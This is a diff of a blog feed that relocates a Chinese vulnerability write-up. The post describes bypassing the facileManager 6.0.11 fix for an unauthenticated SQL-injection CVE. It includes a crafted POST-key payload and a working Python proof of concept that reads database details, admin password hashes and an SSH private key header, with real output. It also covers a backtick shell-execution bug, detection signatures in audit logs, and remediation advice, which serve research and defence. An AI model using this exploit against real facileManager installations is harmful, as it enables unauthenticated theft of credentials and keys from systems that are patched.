@@ -1662,154 +1662,6 @@
       </tags>
   </entry>
   <entry>
-    <title>facileManager 6.0.11 补丁绕过分析，顺手发现两处写歪了的修复代码</title>
-    <url>/2026/12/26/facilemanager-cve-2026-159443-6-0-11-add-path-bypass-backtick/</url>
-    <content><![CDATA[<h2 id="补丁上线后依然能打通"><a class="anchor" href="#补丁上线后依然能打通">#</a> 补丁上线后依然能打通</h2>
-<p>12 月 24 日，VulnCheck 发布了 CVE-2026-159443 记录：facileManager 6.0.10 及更早版本中， <code>admin-servers.php?addserial</code>  这个客户端注册接口不需要会话，带上常量  <code>AUTHKEY: default</code>  和  <code>module_type=CLIENT</code>  就能访问。如果请求里包含  <code>update_from_client=1</code> ，代码会转进各模块的  <code>updateServer()</code> ，把每个 POST 键名直接拼进  <code>UPDATE ... SET $key='$value'</code> 。这里值做了转义，键名却原样拼接，把 SQL 写进参数名里就能执行，随后通过  <code>buildconf.php</code>  读回结果。官方在 6.0.11（fmDNS 7.4.8 /fmDHCP 0.12.4 /fmFirewall 3.4.2 /fmWifi 0.9.5，commit  <code>57e43f91ce</code> ）发布了修复，CVE 记录评分为 CVSS 10.0。</p>
-<p>本地用 Debian 13、PHP 8.4.29 内置服务器和 MariaDB 11.8.9 分别搭了 6.0.9、6.0.10、6.0.11 三套环境。照着公开报告跑通 6.0.10 后，对比了 6.0.11 的补丁 diff，紧接着发两条请求给 6.0.11，居然直接读出了  <code>@@version</code> 。顺着代码往下查，发现了三处公开报告里没提到的问题：</p>
-<ol>
-<li>6.0.11 的白名单整段包在  <code>if (isset($post['update_from_client']))</code>  里面，而客户端自动注册请求本来就不带这个键。也就是说，新建服务器这条路径完全没受补丁保护，四个模块 4/4 都能无认证注入，照常读出用户密码哈希和 SSH 私钥首行；</li>
-<li>fmWifi 0.9.5 的白名单被插进了  <code>if (array_key_exists('group_name', $post))</code>  的 AP 组分支里，处理服务器注册的分支一个字段都没拦；</li>
-<li>fmFirewall 3.4.2 的白名单里把  <code>server_interfaces</code>  写成了 PHP 反引号，每次带上  <code>update_from_client</code>  的请求都会触发一次  <code>/bin/sh -c server_interfaces</code> ，这个字段本身也因为不在白名单里被静默丢弃。</li>
-</ol>
-<a id="more"></a>
-<h2 id="白名单被包进了错误的条件里"><a class="anchor" href="#白名单被包进了错误的条件里">#</a> 白名单被包进了错误的条件里</h2>
-<p>先把 6.0.10 的原来写法摆出来。 <code>fmDNS/classes/class_servers.php</code>  的  <code>addServer()</code> ：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">foreach</span> ($post <span class="keyword">as</span> $key =&gt; $data) &#123;</span><br><span class="line">    <span class="keyword">if</span> (!in_array($key, $exclude)) &#123;</span><br><span class="line">        $sql_fields .= $key . <span class="string">&#x27;, &#x27;</span>;          <span class="comment">// 列名 = 原始 POST 键名</span></span><br><span class="line">        $sql_values .= <span class="string">&quot;&#x27;<span class="subst">$data</span>&#x27;, &quot;</span>;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line">$query = <span class="string">&quot;<span class="subst">$sql_insert</span> <span class="subst">$sql_fields</span> VALUES (<span class="subst">$sql_values</span>)&quot;</span>;</span><br><span class="line">$fmdb-&gt;query($query);</span><br></pre></td></tr></table></figure>
-<p><code>updateServer()</code>  是同一个套路的 UPDATE 版。 <code>cleanAndTrimInputs()</code>  只走  <code>sanitize(trim($v))</code>  处理值，键名一个字节都不动。修复提交给每个  <code>addServer()</code>  /  <code>updateServer()</code>  /  <code>add()</code>  /  <code>update()</code>  都加了一段：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">/** Limit the fields that a client can update */</span></span><br><span class="line"><span class="keyword">if</span> (<span class="keyword">isset</span>($post[<span class="string">&#x27;update_from_client&#x27;</span>])) &#123;</span><br><span class="line">    $allowed_fields = [</span><br><span class="line">        <span class="string">&#x27;server_name&#x27;</span>, <span class="string">&#x27;server_serial_no&#x27;</span>, <span class="string">&#x27;server_update_method&#x27;</span>, <span class="string">&#x27;server_type&#x27;</span>,<span class="string">&#x27;server_version&#x27;</span>,</span><br><span class="line">        <span class="string">&#x27;server_run_as_predefined&#x27;</span>, <span class="string">&#x27;server_run_as&#x27;</span>, <span class="string">&#x27;server_config_file&#x27;</span>,</span><br><span class="line">        <span class="string">&#x27;server_root_dir&#x27;</span>, <span class="string">&#x27;server_zones_dir&#x27;</span>, <span class="string">&#x27;server_chroot_dir&#x27;</span>, <span class="string">&#x27;server_os&#x27;</span>,</span><br><span class="line">        <span class="string">&#x27;server_os_distro&#x27;</span>, <span class="string">&#x27;server_client_version&#x27;</span></span><br><span class="line">    ];</span><br><span class="line">    $exclude = array_merge($exclude, array_diff(array_keys($post), $allowed_fields));</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>问题在于这个  <code>if</code> 。 <code>admin-servers.php</code>  的入口分支长这样：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line">basicGet(<span class="string">&#x27;fm_&#x27;</span> . $__FM_CONFIG[$_POST[<span class="string">&#x27;module_name&#x27;</span>]][<span class="string">&#x27;prefix&#x27;</span>] . <span class="string">&#x27;servers&#x27;</span>, $_POST[<span class="string">&#x27;server_name&#x27;</span>], <span class="string">&#x27;server_&#x27;</span>, <span class="string">&#x27;server_name&#x27;</span>);</span><br><span class="line"><span class="keyword">if</span> ($fmdb-&gt;num_rows) &#123;</span><br><span class="line">    ...</span><br><span class="line">    <span class="keyword">if</span> ($_POST[<span class="string">&#x27;update_from_client&#x27;</span>] == <span class="literal">true</span>) $update_server = moduleAddServer(<span class="string">&#x27;update&#x27;</span>);</span><br><span class="line">&#125; <span class="keyword">else</span> &#123;</span><br><span class="line">    <span class="keyword">if</span> (getOption(<span class="string">&#x27;client_auto_register&#x27;</span>)) &#123;</span><br><span class="line">        $add_server = moduleAddServer(<span class="string">&#x27;add&#x27;</span>);     <span class="comment">// 新服务器名走这里</span></span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>一条自动注册的 POST 里不会带  <code>update_from_client</code>  这个键（它只是老客户端更新时才加的开关）。于是 6.0.11 上：请求里的  <code>server_name</code>  在库里查不到 →  <code>moduleAddServer('add')</code>  → 进  <code>addServer()</code>  →  <code>isset($post['update_from_client'])</code>  为假 → 白名单整段跳过 →  <code>$sql_fields .= $key</code>  还是 6.0.10 的原始键名。补丁只补住了它以为会被打的那一半。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798325771279-q1k9a-fig1_flow.png?v=3" alt="" /></p>
-<p>对照实验也说明白这件事：同样的键、带  <code>update_from_client=1</code> ，6.0.11 上白名单生效，注入键被  <code>array_diff</code>  排除，服务器行落库为  <code>disabled</code> 、 <code>server_version</code>  为 NULL；显式写  <code>update_from_client=0</code>  也一样被挡，因为  <code>isset()</code>  不看值。只有把整个键从 POST 里拿掉，白名单才会凭空消失。</p>
-<h2 id="利用-addserver-的-insert-读回数据"><a class="anchor" href="#利用-addserver-的-insert-读回数据">#</a> 利用 addServer 的 INSERT 读回数据</h2>
-<p><code>addServer()</code>  拼的是  <code>REPLACE INTO \</code> fm_dns_servers` (<span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML"><semantics><mrow><mi>s</mi><mi>q</mi><msub><mi>l</mi><mi>f</mi></msub><mi>i</mi><mi>e</mi><mi>l</mi><mi>d</mi><mi>s</mi><mo stretchy="false">)</mo><mi>V</mi><mi>A</mi><mi>L</mi><mi>U</mi><mi>E</mi><mi>S</mi><mo stretchy="false">(</mo></mrow><annotation encoding="application/x-tex">sql_fields) VALUES (</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:1.036108em;vertical-align:-0.286108em;"></span><span class="mord mathdefault">s</span><span class="mord mathdefault" style="margin-right:0.03588em;">q</span><span class="mord"><span class="mord mathdefault" style="margin-right:0.01968em;">l</span><span class="msupsub"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:0.3361079999999999em;"><span style="top:-2.5500000000000003em;margin-left:-0.01968em;margin-right:0.05em;"><span class="pstrut" style="height:2.7em;"></span><span class="sizing reset-size6 size3 mtight"><span class="mord mathdefault mtight" style="margin-right:0.10764em;">f</span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:0.286108em;"><span></span></span></span></span></span></span><span class="mord mathdefault">i</span><span class="mord mathdefault">e</span><span class="mord mathdefault" style="margin-right:0.01968em;">l</span><span class="mord mathdefault">d</span><span class="mord mathdefault">s</span><span class="mclose">)</span><span class="mord mathdefault" style="margin-right:0.22222em;">V</span><span class="mord mathdefault">A</span><span class="mord mathdefault">L</span><span class="mord mathdefault" style="margin-right:0.10903em;">U</span><span class="mord mathdefault" style="margin-right:0.05764em;">E</span><span class="mord mathdefault" style="margin-right:0.05764em;">S</span><span class="mopen">(</span></span></span></span>sql_values) <code>，列清单和值清单在同一个 </code> foreach <code>里按相同顺序长出来。键名可控、顺序可控，就能把列清单提前闭合，自己接一整段</code>  VALUES`。</p>
-<p>跑通用的键名是 147 字节（不算服务器名和 serial）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">server_status,server_installed,server_version)/**/VALUES/**/(&#x27;atk-bp1&#x27;,&#x27;52468013&#x27;,&#x27;/etc/bind&#x27;,&#x27;/etc/bind/zones&#x27;,&#x27;active&#x27;,&#x27;yes&#x27;,(SELECT/**/CONCAT(@@version,0x7c,user(),0x7c,database())))#</span><br></pre></td></tr></table></figure>
-<p>它在 MariaDB general_log 里落成下面这条语句（尾部省略）：</p>
-<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">REPLACE</span> <span class="keyword">INTO</span> <span class="string">`fm_dns_servers`</span> (server_name, server_serial_no, server_root_dir, server_zones_dir, server_status,server_installed,server_version)<span class="comment">/**/</span><span class="keyword">VALUES</span><span class="comment">/**/</span>(<span class="string">&#x27;atk-bp1&#x27;</span>,<span class="string">&#x27;52468013&#x27;</span>,<span class="string">&#x27;/etc/bind&#x27;</span>,<span class="string">&#x27;/etc/bind/zones&#x27;</span>,<span class="string">&#x27;active&#x27;</span>,<span class="string">&#x27;yes&#x27;</span>,(<span class="keyword">SELECT</span><span class="comment">/**/</span><span class="keyword">CONCAT</span>(@@<span class="keyword">version</span>,<span class="number">0x7c</span>,<span class="keyword">user</span>(),<span class="number">0x7c</span>,<span class="keyword">database</span>())))<span class="comment">#, server_type, server_update_method, ..., account_id) VALUES (&#x27;atk-bp1&#x27;, &#x27;52468013&#x27;, &#x27;x&#x27;, &#x27;bind9&#x27;, ...)</span></span><br></pre></td></tr></table></figure>
-<p>前四个键（ <code>server_name</code> 、 <code>server_serial_no</code> 、 <code>server_root_dir</code> 、 <code>server_zones_dir</code> ）是普通字段，值被转义，它们只负责占住前四列；第五个键名负责闭合列清单、给出 7 个值（4 +  <code>server_status</code>  +  <code>server_installed</code>  +  <code>server_version</code> ）、再用  <code>#</code>  把引擎拼出来的尾巴（包括它原本的 VALUES 清单）全注释掉。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798325775354-lhbsk-fig2_sql.png?v=3" alt="" /></p>
-<p>这条路上踩了四个坑，全是实测撞出来的：</p>
-<p>:::warning 四个必须对齐的细节</p>
-<ol>
-<li><strong>PHP 会把参数名里的空格换成下划线</strong>。第一版里写了  <code>) VALUES ('active'...)</code> ，general_log 里变成  <code>)_VALUES_(</code> ，语法错误。空格全部换成  <code>/**/</code> 。</li>
-<li><strong> <code>--</code>  注释后面要跟空白</strong>，而那个空白同样会被 PHP 换成  <code>_</code> ，所以结尾用  <code>#</code> （MySQL/MariaDB 里  <code>#</code>  到行尾，不需要空白）。</li>
-<li><strong>STRICT_TRANS_TABLES 下  <code>fm_dns_servers.server_root_dir</code>  /  <code>server_zones_dir</code>  没有默认值</strong>，只给 3 列会报  <code>ERROR 1364 Field 'server_root_dir' doesn't have a default value</code> 。列清单里把这两个字段一起带上，7 列对 7 值。</li>
-<li><strong>回读只能读第一次</strong>。 <code>buildconf.php</code>  先用  <code>getNameFromID()</code>  取  <code>server_version</code>  拼响应，发出响应前又会调  <code>updateServerVersion()</code>  用 POST 里的空值把它覆盖成  <code>''</code> ，第二次再读就是空串了。所以每读一条值都要换一个新的服务器名。<br />
-:::</li>
-</ol>
-<p>自写的 PoC 主体就这么点（Python，requests）：</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> re, requests</span><br><span class="line"></span><br><span class="line">BASE = <span class="string">&quot;http://127.0.0.1:25511&quot;</span></span><br><span class="line">H = &#123;<span class="string">&quot;AUTHKEY&quot;</span>: <span class="string">&quot;default&quot;</span>&#125;</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">field</span>(<span class="params">body: bytes, name: str</span>):</span></span><br><span class="line">    m = re.search(r<span class="string">b&#x27;s:%d:&quot;%s&quot;;s:(\d+):&quot;&#x27;</span> % (len(name), name.encode()), body)</span><br><span class="line">    <span class="keyword">return</span> body[m.end():m.end() + int(m.group(<span class="number">1</span>))].decode() <span class="keyword">if</span> m <span class="keyword">else</span> <span class="literal">None</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">read_once</span>(<span class="params">name, serial, expr</span>):</span></span><br><span class="line">    key = (<span class="string">&quot;server_status,server_installed,server_version)/**/VALUES/**/(&quot;</span></span><br><span class="line">           <span class="string">f&quot;&#x27;<span class="subst">&#123;name&#125;</span>&#x27;,&#x27;<span class="subst">&#123;serial&#125;</span>&#x27;,&#x27;/etc/bind&#x27;,&#x27;/etc/bind/zones&#x27;,&quot;</span></span><br><span class="line">           <span class="string">f&quot;&#x27;active&#x27;,&#x27;yes&#x27;,(SELECT/**/<span class="subst">&#123;expr&#125;</span>))#&quot;</span>)</span><br><span class="line">    requests.post(<span class="string">f&quot;<span class="subst">&#123;BASE&#125;</span>/admin-servers.php?addserial&quot;</span>, headers=H, timeout=<span class="number">60</span>, data=[</span><br><span class="line">        (<span class="string">&quot;server_name&quot;</span>, name), (<span class="string">&quot;server_serial_no&quot;</span>, serial),</span><br><span class="line">        (<span class="string">&quot;server_root_dir&quot;</span>, <span class="string">&quot;/etc/bind&quot;</span>), (<span class="string">&quot;server_zones_dir&quot;</span>, <span class="string">&quot;/etc/bind/zones&quot;</span>),</span><br><span class="line">        (key, <span class="string">&quot;x&quot;</span>),                                    <span class="comment"># 键名就是载荷</span></span><br><span class="line">        (<span class="string">&quot;module_name&quot;</span>, <span class="string">&quot;fmDNS&quot;</span>), (<span class="string">&quot;module_type&quot;</span>, <span class="string">&quot;CLIENT&quot;</span>), (<span class="string">&quot;compress&quot;</span>, <span class="string">&quot;0&quot;</span>),</span><br><span class="line">        (<span class="string">&quot;server_type&quot;</span>, <span class="string">&quot;bind9&quot;</span>), (<span class="string">&quot;server_update_method&quot;</span>, <span class="string">&quot;cron&quot;</span>), (<span class="string">&quot;server_os&quot;</span>, <span class="string">&quot;Linux&quot;</span>),</span><br><span class="line">    ])                                                 <span class="comment"># 注意：整条请求不带 update_from_client</span></span><br><span class="line">    r = requests.post(<span class="string">f&quot;<span class="subst">&#123;BASE&#125;</span>/buildconf.php&quot;</span>, headers=H, timeout=<span class="number">60</span>, data=[</span><br><span class="line">        (<span class="string">&quot;module_name&quot;</span>, <span class="string">&quot;fmDNS&quot;</span>), (<span class="string">&quot;module_type&quot;</span>, <span class="string">&quot;CLIENT&quot;</span>), (<span class="string">&quot;compress&quot;</span>, <span class="string">&quot;0&quot;</span>),</span><br><span class="line">        (<span class="string">&quot;SERIALNO&quot;</span>, serial), (<span class="string">&quot;action&quot;</span>, <span class="string">&quot;buildconf&quot;</span>),</span><br><span class="line">    ])</span><br><span class="line">    <span class="keyword">return</span> field(r.content, <span class="string">&quot;server_version&quot;</span>)</span><br><span class="line"></span><br><span class="line">q = <span class="keyword">lambda</span> s: s.replace(<span class="string">&quot; &quot;</span>, <span class="string">&quot;/**/&quot;</span>)</span><br><span class="line">print(read_once(<span class="string">&quot;atk-r1&quot;</span>, <span class="string">&quot;52468020&quot;</span>, q(<span class="string">&quot;CONCAT(@@version,0x7c,user(),0x7c,database())&quot;</span>)))</span><br><span class="line">print(read_once(<span class="string">&quot;atk-r2&quot;</span>, <span class="string">&quot;52468021&quot;</span>, q(<span class="string">&quot;GROUP_CONCAT(user_login,0x3a,user_password) FROM fm_users&quot;</span>)))</span><br><span class="line">print(read_once(<span class="string">&quot;atk-r3&quot;</span>, <span class="string">&quot;52468022&quot;</span>, q(<span class="string">&quot;SUBSTRING_INDEX(option_value,0x0a,1) FROM fm_options WHERE option_name=0x7373685f6b65795f70726976&quot;</span>)))</span><br></pre></td></tr></table></figure>
-<p>6.0.11 上的真实返回：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">11.8.9-MariaDB-0+deb13u1 from Debian|fmlab@localhost|fm611</span><br><span class="line">admin:$2y$12$o78uIeeOjvwm2HR2qd2/t.Bo4YyhnylVCj4fn7T.iwqNQsaT6g3wS</span><br><span class="line">-----BEGIN OPENSSH PRIVATE KEY-----</span><br></pre></td></tr></table></figure>
-<p>键名里塞  <code>SELECT SLEEP(3)</code> ，整条请求耗时 3.03 秒，时间盲注这条路也在。读一条值 = 一次  <code>addserial</code>  + 一次  <code>buildconf.php</code> ，两次 POST，没有会话、没有 cookie、不需要知道任何已有服务器名（ <code>client_auto_register</code>  默认就是 1）。</p>
-<p>顺便记一个检测特征： <code>addServer()</code>  会把未识别的键名交给  <code>formatLogKeyData('server_', $key, $data)</code>  记进  <code>fm_logs</code> ，审计表里会留下完整载荷，例如  <code>Added server with the following:</code>  下面挂着  <code>Status,installed,version)/**/VALUES/**/('fw-3885',...)</code> 。nginx 访问日志里只能看到  <code>POST /admin-servers.php?addserial</code> ，参数全在请求体里；事后排查得去翻 fM 自己的审计表，筛查  <code>)/**/VALUES</code>  或包含  <code>#</code>  的键名。</p>
-<h2 id="四个模块的实测结果"><a class="anchor" href="#四个模块的实测结果">#</a> 四个模块的实测结果</h2>
-<p>用同一套两请求 PoC 测试了 6.0.11 的四个模块（先在后台安装激活各模块，发不带  <code>update_from_client</code>  的  <code>addserial</code> ，再用对应模块的  <code>buildconf.php</code>  读回结果）：</p>
-<table>
-<thead>
-<tr>
-<th>模块（6.0.11 里的版本）</th>
-<th>带 update_from_client=1</th>
-<th>不带这个键（自动注册）</th>
-<th>备注</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>fmDNS 7.4.8</td>
-<td>挡住（行 disabled、值为 NULL）</td>
-<td><strong>绕过成功</strong>，读回库名  <code>fm611</code></td>
-<td>白名单整段包在 isset 里</td>
-</tr>
-<tr>
-<td>fmDHCP 0.12.4</td>
-<td>挡住</td>
-<td><strong>绕过成功</strong></td>
-<td>写法同 fmDNS</td>
-</tr>
-<tr>
-<td>fmFirewall 3.4.2</td>
-<td>挡住（还顺手跑了 sh，见下一节）</td>
-<td><strong>绕过成功</strong></td>
-<td>白名单还有反引号笔误</td>
-</tr>
-<tr>
-<td>fmWifi 0.9.5</td>
-<td><strong>绕过成功</strong></td>
-<td><strong>绕过成功</strong></td>
-<td>白名单插进了 group_name 分支</td>
-</tr>
-</tbody>
-</table>
-<p>fmWifi 的问题尤其尴尬。0.9.5 的  <code>add()</code>  里，白名单（第 140–146 行）被放进了  <code>if (array_key_exists('group_name', $post))</code> （第 129 行）的 AP 组分支；带上  <code>group_name</code>  时它只过滤写入  <code>fm_wifi_server_groups</code>  的字段，而真正写入  <code>fm_wifi_servers</code>  的逻辑（第 185–190 行）仍旧沿用  <code>$exclude = array_merge($global_form_field_excludes, array('server_id'))</code> ，没有套白名单。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798325780812-oygy4-fig3_matrix.png?v=3" alt="" /></p>
-<h2 id="fmfirewall-342-数组里的反引号笔误"><a class="anchor" href="#fmfirewall-342-数组里的反引号笔误">#</a> fmFirewall 3.4.2 数组里的反引号笔误</h2>
-<p>fmFirewall 3.4.2 的  <code>add()</code> （第 116–122 行）和  <code>update()</code> （第 210–215 行）各有一份一模一样的数组：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (<span class="keyword">isset</span>($post[<span class="string">&#x27;update_from_client&#x27;</span>])) &#123;</span><br><span class="line">    $allowed_fields = [</span><br><span class="line">        <span class="string">&#x27;server_name&#x27;</span>, <span class="string">&#x27;server_serial_no&#x27;</span>, <span class="string">&#x27;server_update_method&#x27;</span>, <span class="string">&#x27;server_type&#x27;</span>,</span><br><span class="line">        <span class="string">&#x27;server_version&#x27;</span>, <span class="string">&#x27;server_config_file&#x27;</span>, `server_interfaces`, <span class="string">&#x27;server_os&#x27;</span>,</span><br><span class="line">        <span class="string">&#x27;server_os_distro&#x27;</span>, <span class="string">&#x27;server_client_version&#x27;</span>, <span class="string">&#x27;server_serial_no&#x27;</span></span><br><span class="line">    ];</span><br><span class="line">    $exclude = array_merge($exclude, array_diff(array_keys($post), $allowed_fields));</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>注意  <code>server_interfaces</code>  两边包的是反引号，不是单引号。在 PHP 里反引号是 shell 执行运算符，等价于  <code>shell_exec('server_interfaces')</code> 。每当  <code>isset($post['update_from_client'])</code>  成立，这个数组字面量就会被求值，导致 6.0.11（fmFirewall 3.4.2）每收到一次带  <code>update_from_client</code>  的上报就在服务器上执行  <code>/bin/sh -c server_interfaces</code> 。从  <code>php -S</code>  的 stderr 能看到它和请求发生在同一秒：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[Sun Dec 27 06:24:57 2026] 127.0.0.1:27636 Accepted</span><br><span class="line">sh: 1: server_interfaces: not found</span><br><span class="line">[Sun Dec 27 06:24:57 2026] 127.0.0.1:27636 [200]: POST /admin-servers.php?addserial</span><br></pre></td></tr></table></figure>
-<p>这里的影响要分两层客观说明：命令名是写死的常量，不算直接的命令注入，除非  <code>PATH</code>  里本来就有叫  <code>server_interfaces</code>  的可执行文件（那属于预置条件）。但它确实造成了功能缺陷：反引号执行结果为 NULL，白名单里等于少了  <code>server_interfaces</code> ，客户端上报的值会被  <code>array_diff</code>  过滤掉。实测发送  <code>server_interfaces=eth0,eth1</code>  给 6.0.11 的 fmFirewall，入库结果是 NULL，同样的请求在 6.0.10 里则能正常写入。另外数组里  <code>server_serial_no</code>  还重复写了两遍，看起来 3.4.2 的白名单分支合入前没有实际运行过。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798325784647-9udma-fig4_backtick.png?v=3" alt="" /></p>
-<h2 id="版本对比与修复建议"><a class="anchor" href="#版本对比与修复建议">#</a> 版本对比与修复建议</h2>
-<p>三个版本各起一套实例、同一套 PoC 的结果：</p>
-<table>
-<thead>
-<tr>
-<th>版本</th>
-<th>update_from_client=1</th>
-<th>不带该键</th>
-<th>说明</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>6.0.9</td>
-<td>可读（3.04 s / SLEEP (3)）</td>
-<td>可读</td>
-<td>与 6.0.10 同一段代码</td>
-</tr>
-<tr>
-<td>6.0.10</td>
-<td>可读（3.03 s）</td>
-<td>可读</td>
-<td>公开 advisory 的版本</td>
-</tr>
-<tr>
-<td>6.0.11</td>
-<td>挡住</td>
-<td><strong>可读</strong>（3.03 s）</td>
-<td>本文的绕过</td>
-</tr>
-</tbody>
-</table>
-<p>公开公告里写的是「earlier versions are very likely affected (not tested)」，这次补上了 6.0.9 的实测结果。再往前追溯， <code>$sql_fields .= $key</code>  这种拼法在 git 历史里至少可以追到 v4.0.0（v4.0.0、v5.0.0、v5.4.4、v6.0.0 的 fmDNS  <code>class_servers.php</code>  都是同样的写法），不过老版本的安装流程没能跑通模块激活，所以 6.0.0 和 5.4.4 这里只给代码层面的判断，不算实测。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798325788403-mak3c-fig5_timeline.png?v=3" alt="" /></p>
-<p>要真把这条链堵上，光把白名单挪个位置不够：</p>
-<p>:::note success 给维护者和运维的建议</p>
-<ul>
-<li><strong>把白名单的判断从  <code>isset($post['update_from_client'])</code>  里拿出来</strong>：客户端路径的  <code>addServer()</code>  和  <code>updateServer()</code>  都无条件按  <code>$allowed_fields</code>  过滤， <code>server_status</code> 、 <code>server_installed</code>  这类字段一律不让客户端碰。</li>
-<li><strong>fmWifi</strong>：把  <code>add()</code>  里的白名单块从  <code>group_name</code>  分支挪回服务器分支；<strong>fmFirewall</strong>：把两处反引号改回单引号。</li>
-<li>已经暴露过的实例：翻  <code>fm_dns_servers</code>  /  <code>fm_fw_servers</code>  /  <code>fm_dhcp_servers</code>  /  <code>fm_wifi_servers</code>  里有没有陌生  <code>server_name</code> ，翻  <code>fm_logs</code>  里有没有键名带  <code>#</code>  /  <code>)/**/VALUES</code>  的记录，然后换掉 SSH 密钥对和用户口令。</li>
-<li><code>client_auto_register</code>  关掉能消掉 add 这条路，但入口那条  <code>AUTHKEY: default</code>  还是常量；控制台别对公网开。<br />
-:::</li>
-</ul>
-<p>上述几处问题都位于各模块目录下的  <code>server/fm-modules/&lt;module&gt;/classes/class_servers.php</code> 。在 6.0.11 里，fmDNS 的改动位置在第 134 行和第 150 行，fmFirewall 在第 119 行和第 212 行，fmWifi 则在第 129、140 和 190 行。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞复现</tag>
-        <tag>CVE-2026-159443</tag>
-        <tag>facileManager</tag>
-        <tag>SQL注入</tag>
-        <tag>补丁绕过</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>为什么说 Forgejo CVE-2026-159194 拦的远不止 describe</title>
     <url>/2026/12/24/forgejo-159194-revision-expression-variants/</url>
     <content><![CDATA[<p>Forgejo 在 12 月 23 日发布了 15.0.15 和 17.0.5，修复 CVE-2026-159194（CVSS 9.9）：创建 PR 时，base 字段可以填入一段 git 能解析、但并不是真实分支的名字，导致  <code>pull_request_target</code>  workflow 从攻击者的 commit 中被读出并在 base 仓库上下文里执行。公开分析（Corgea 的补丁解读）主要把这个问题归结为「git describe 形态的 base ref」。</p>
@@ -2198,6 +2050,154 @@
         <tag>Forgejo</tag>
         <tag>pull_request_target</tag>
         <tag>Actions</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>facileManager 6.0.11 补丁绕过分析，顺手发现两处写歪了的修复代码</title>
+    <url>/2026/12/26/facilemanager-cve-2026-159443-6-0-11-add-path-bypass-backtick/</url>
+    <content><![CDATA[<h2 id="补丁上线后依然能打通"><a class="anchor" href="#补丁上线后依然能打通">#</a> 补丁上线后依然能打通</h2>
+<p>12 月 24 日，VulnCheck 发布了 CVE-2026-159443 记录：facileManager 6.0.10 及更早版本中， <code>admin-servers.php?addserial</code>  这个客户端注册接口不需要会话，带上常量  <code>AUTHKEY: default</code>  和  <code>module_type=CLIENT</code>  就能访问。如果请求里包含  <code>update_from_client=1</code> ，代码会转进各模块的  <code>updateServer()</code> ，把每个 POST 键名直接拼进  <code>UPDATE ... SET $key='$value'</code> 。这里值做了转义，键名却原样拼接，把 SQL 写进参数名里就能执行，随后通过  <code>buildconf.php</code>  读回结果。官方在 6.0.11（fmDNS 7.4.8 /fmDHCP 0.12.4 /fmFirewall 3.4.2 /fmWifi 0.9.5，commit  <code>57e43f91ce</code> ）发布了修复，CVE 记录评分为 CVSS 10.0。</p>
+<p>本地用 Debian 13、PHP 8.4.29 内置服务器和 MariaDB 11.8.9 分别搭了 6.0.9、6.0.10、6.0.11 三套环境。照着公开报告跑通 6.0.10 后，对比了 6.0.11 的补丁 diff，紧接着发两条请求给 6.0.11，居然直接读出了  <code>@@version</code> 。顺着代码往下查，发现了三处公开报告里没提到的问题：</p>
+<ol>
+<li>6.0.11 的白名单整段包在  <code>if (isset($post['update_from_client']))</code>  里面，而客户端自动注册请求本来就不带这个键。也就是说，新建服务器这条路径完全没受补丁保护，四个模块 4/4 都能无认证注入，照常读出用户密码哈希和 SSH 私钥首行；</li>
+<li>fmWifi 0.9.5 的白名单被插进了  <code>if (array_key_exists('group_name', $post))</code>  的 AP 组分支里，处理服务器注册的分支一个字段都没拦；</li>
+<li>fmFirewall 3.4.2 的白名单里把  <code>server_interfaces</code>  写成了 PHP 反引号，每次带上  <code>update_from_client</code>  的请求都会触发一次  <code>/bin/sh -c server_interfaces</code> ，这个字段本身也因为不在白名单里被静默丢弃。</li>
+</ol>
+<a id="more"></a>
+<h2 id="白名单被包进了错误的条件里"><a class="anchor" href="#白名单被包进了错误的条件里">#</a> 白名单被包进了错误的条件里</h2>
+<p>先把 6.0.10 的原来写法摆出来。 <code>fmDNS/classes/class_servers.php</code>  的  <code>addServer()</code> ：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">foreach</span> ($post <span class="keyword">as</span> $key =&gt; $data) &#123;</span><br><span class="line">    <span class="keyword">if</span> (!in_array($key, $exclude)) &#123;</span><br><span class="line">        $sql_fields .= $key . <span class="string">&#x27;, &#x27;</span>;          <span class="comment">// 列名 = 原始 POST 键名</span></span><br><span class="line">        $sql_values .= <span class="string">&quot;&#x27;<span class="subst">$data</span>&#x27;, &quot;</span>;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line">$query = <span class="string">&quot;<span class="subst">$sql_insert</span> <span class="subst">$sql_fields</span> VALUES (<span class="subst">$sql_values</span>)&quot;</span>;</span><br><span class="line">$fmdb-&gt;query($query);</span><br></pre></td></tr></table></figure>
